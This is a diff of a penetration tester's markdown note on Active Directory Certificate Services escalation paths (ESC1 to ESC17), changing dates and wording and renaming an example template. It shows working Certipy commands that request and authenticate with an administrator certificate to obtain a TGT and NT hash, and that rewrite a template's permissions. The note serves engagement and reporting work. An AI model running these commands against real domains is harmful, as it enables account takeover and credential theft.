@@ -1,14 +1,14 @@
 ---
 title: "AD CS Attacks (ESC1 to ESC17)"
 created: 2026-12-24
-updated: 2026-12-24
+updated: 2026-12-25
 type: technique
 tags: [technique, active-directory, windows, privilege-escalation, kerberos, certificates]
 ---
 
 **Active Directory Certificate Services** (AD CS) is Microsoft's certificate authority. Its certificates can be used to **log on**: a domain controller accepts one through Kerberos **PKINIT** in place of a password. Whoever gets a certificate with someone else's name on it can log on as that person.
 
-SpecterOps numbered the first eight ways to do that **ESC1 to ESC8** in 2021. Others added to the list, and Certipy's wiki documents **ESC1 to ESC17** today. A certificate also keeps working after its owner changes their password, so AD CS is a way to stay as well as a way up.
+SpecterOps numbered the first eight ways to do that **ESC1 to ESC8** in 2021. Others added to the list, and Certipy's wiki documents **ESC1 to ESC17** today. A certificate also keeps working after its owner changes their password, so AD CS provides persistence as well as privilege escalation.
 
 ![The seventeen ESC numbers grouped by where the flaw sits: templates, CA settings, web pages, directory objects, account mapping and key storage](../../../Attachments/figures/adcs-esc-map.svg)
 
@@ -83,7 +83,7 @@ certipy req -u anna@corp.example -p 'PASS' -dc-ip 192.0.2.10 -target ca01.corp.e
 certipy auth -pfx administrator.pfx -dc-ip 192.0.2.10
 ```
 
-`auth` returns a TGT and, through the same Kerberos exchange, the account's NT hash. Because the hash comes along, a report should ask for the password to be reset **and** the certificate to be revoked.
+`auth` returns a TGT and, through the same Kerberos exchange, the account's NT hash. Because the hash is exposed as well, the report should recommend resetting the password **and** revoking the certificate.
 
 ## ESC8 and ESC11: Relay to the CA
 
@@ -103,13 +103,13 @@ Then coerce the DC. See [[NTLM Relay and Coercion]] for that half.
 
 ```bash
 certipy template -u anna@corp.example -p 'PASS' -dc-ip 192.0.2.10 \
-    -template 'SecureFiles' -write-default-configuration 'S-1-5-21-...-1104'   # your SID, saves the old configuration first
+    -template 'DocSigning' -write-default-configuration 'S-1-5-21-...-1104'   # your SID, saves the old configuration first
 # ... request as in ESC1 ...
 certipy template -u anna@corp.example -p 'PASS' -dc-ip 192.0.2.10 \
-    -template 'SecureFiles' -write-configuration SecureFiles.json -no-save
+    -template 'DocSigning' -write-configuration DocSigning.json -no-save
 ```
 
-Without a SID, Certipy gives **Authenticated Users** full control, and until you restore the template anyone in the domain can use it. On an engagement, agree on this step beforehand and restore the template at once.
+Without a SID, Certipy gives **Authenticated Users** full control, so anyone in the domain can use the template until it is restored. On an engagement, get approval for this step beforehand and restore the template immediately.
 
 ## Outside the List: Certighost
 
